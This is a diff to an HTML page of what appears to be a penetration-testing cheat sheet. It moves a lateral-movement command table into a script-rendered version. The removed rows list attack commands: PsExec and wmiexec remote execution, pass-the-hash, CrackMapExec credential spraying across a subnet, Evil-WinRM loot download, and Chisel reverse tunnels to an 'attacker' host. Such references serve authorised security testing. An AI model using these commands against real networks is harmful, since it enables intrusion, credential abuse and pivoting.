@@ -20,121 +20,8 @@
 
 <div class="grid">
   <div class="modal" style="margin: 0 auto 3rem; max-width: 1000px; cursor: default;">
-    <table>
+    <table id="toolsTable">
       <tr><th>Tool</th><th>Description</th></tr>
-
-      <tr class="tool-row" data-toggle="cmd-psexec">
-        <td>PsExec</td><td>Execute commands on remote Windows hosts</td>
-      </tr>
-      <tr id="cmd-psexec" class="command-row">
-  <td colspan="2" class="command-cell">
-
-    <div class="comment-line">---- Common -----</div>
-    <div>[Interactive shell] — psexec \\&lt;IP&gt; -u user -p password cmd.exe</div>
-    <div>[Impacket variant] — psexec.py domain/user:pass@&lt;IP&gt;</div>
-
-    <div class="comment-line">---- Options -----</div>
-    <div>[Run as SYSTEM] — psexec \\&lt;IP&gt; -s cmd.exe</div>
-    <div>[Copy & run binary] — psexec \\&lt;IP&gt; -c payload.exe</div>
-    <div>[Pass the hash] — psexec.py -hashes &lt;LM:NT&gt; domain/user@&lt;IP&gt;</div>
-
-  </td>
-</tr>
-
-      <tr class="tool-row" data-toggle="cmd-wmiexec">
-        <td>WMIExec</td><td>Use WMI for remote command execution</td>
-      </tr>
-      <tr id="cmd-wmiexec" class="command-row">
-  <td colspan="2" class="command-cell">
-
-    <div class="comment-line">---- Common -----</div>
-    <div>[Semi-interactive shell] — wmiexec.py domain/user:pass@&lt;IP&gt;</div>
-    <div>[Pass the hash] — wmiexec.py -hashes &lt;LM:NT&gt; domain/user@&lt;IP&gt;</div>
-
-    <div class="comment-line">---- Options -----</div>
-    <div>[Run single command] — wmiexec.py domain/user:pass@&lt;IP&gt; "whoami /all"</div>
-    <div>[Blind / no output] — wmiexec.py -nooutput domain/user:pass@&lt;IP&gt;</div>
-
-  </td>
-</tr>
-
-      <tr class="tool-row" data-toggle="cmd-evilwinrm-lat">
-        <td>Evil-WinRM</td><td>WinRM shell used for lateral movement</td>
-      </tr>
-      <tr id="cmd-evilwinrm-lat" class="command-row">
-  <td colspan="2" class="command-cell">
-
-    <div class="comment-line">---- Common -----</div>
-    <div>[Connect] — evil-winrm -i &lt;IP&gt; -u user -p password</div>
-    <div>[Pass the hash] — evil-winrm -i &lt;IP&gt; -u user -H &lt;HASH&gt;</div>
-
-    <div class="comment-line">---- Options -----</div>
-    <div>[Load PowerShell scripts] — evil-winrm -i &lt;IP&gt; -u user -p password -s /path/scripts/</div>
-    <div>[Load executables] — evil-winrm -i &lt;IP&gt; -u user -p password -e /path/exes/</div>
-
-    <div class="comment-line">---- File transfer -----</div>
-    <div>[Upload] — upload local.txt C:\Windows\Temp\local.txt</div>
-    <div>[Download] — download C:\Windows\Temp\loot.txt local.txt</div>
-
-  </td>
-</tr>
-
-      <tr class="tool-row" data-toggle="cmd-cme-lat">
-        <td>CrackMapExec</td><td>Spray creds and pivot across hosts</td>
-      </tr>
-      <tr id="cmd-cme-lat" class="command-row">
-  <td colspan="2" class="command-cell">
-
-    <div class="comment-line">---- Common -----</div>
-    <div>[Scan subnet] — crackmapexec smb 10.0.0.0/24 -u user -p password</div>
-    <div>[Pass the hash] — crackmapexec smb &lt;IP&gt; -u user -H &lt;HASH&gt;</div>
-
-    <div class="comment-line">---- Pivot -----</div>
-    <div>[Execute across subnet] — crackmapexec smb 10.0.0.0/24 -u user -p password -x whoami</div>
-    <div>[Find local-admin access] — crackmapexec smb 10.0.0.0/24 -u user -p password --local-auth</div>
-
-  </td>
-</tr>
-
-      <tr class="tool-row" data-toggle="cmd-ssh-tunnel">
-        <td>SSH tunneling</td><td>Forward ports and pivot through SSH</td>
-      </tr>
-      <tr id="cmd-ssh-tunnel" class="command-row">
-  <td colspan="2" class="command-cell">
-
-    <div class="comment-line">---- Common -----</div>
-    <div>[Local port forward] — ssh -L 8080:internal:80 user@jumpbox</div>
-    <div>[Remote port forward] — ssh -R 4444:127.0.0.1:4444 user@jumpbox</div>
-    <div>[Dynamic (SOCKS proxy)] — ssh -D 1080 user@jumpbox</div>
-
-    <div class="comment-line">---- Options -----</div>
-    <div>[Background, no shell] — ssh -fN -L 8080:internal:80 user@jumpbox</div>
-    <div>[SSH with key] — ssh -i key.pem -L 8080:internal:80 user@jumpbox</div>
-    <div>[Route through SOCKS] — proxychains curl http://internal</div>
-
-  </td>
-</tr>
-
-      <tr class="tool-row" data-toggle="cmd-chisel">
-        <td>Chisel</td><td>TCP tunneling and reverse proxies</td>
-      </tr>
-      <tr id="cmd-chisel" class="command-row">
-  <td colspan="2" class="command-cell">
-
-    <div class="comment-line">---- Common -----</div>
-    <div>[Start server] — chisel server -p 8000 --reverse</div>
-    <div>[Reverse tunnel client] — chisel client attacker:8000 R:8080:internal:80</div>
-
-    <div class="comment-line">---- Modes -----</div>
-    <div>[Forward proxy client] — chisel client attacker:8000 8080:internal:80</div>
-    <div>[SOCKS5 proxy] — chisel client attacker:8000 R:socks</div>
-
-    <div class="comment-line">---- Options -----</div>
-    <div>[Authenticated server] — chisel server -p 8000 --auth user:pass --reverse</div>
-    <div>[Fingerprint pinning] — chisel client --fingerprint &lt;FP&gt; attacker:8000 R:socks</div>
-
-  </td>
-</tr>
     </table>
   </div>
 </div>
@@ -142,6 +29,7 @@
 <script src="../assets/script/tools-page-boot.js"></script>
 
 <script src="../config/tools/lateral.js"></script>
+<script src="../assets/script/tools-render.js"></script>
 <script src="../assets/script/wallpaper-loader.js"></script>
 <script src="../assets/script/theme-accent.js"></script>
 <script src="../assets/script/copy-commands.js"></script>
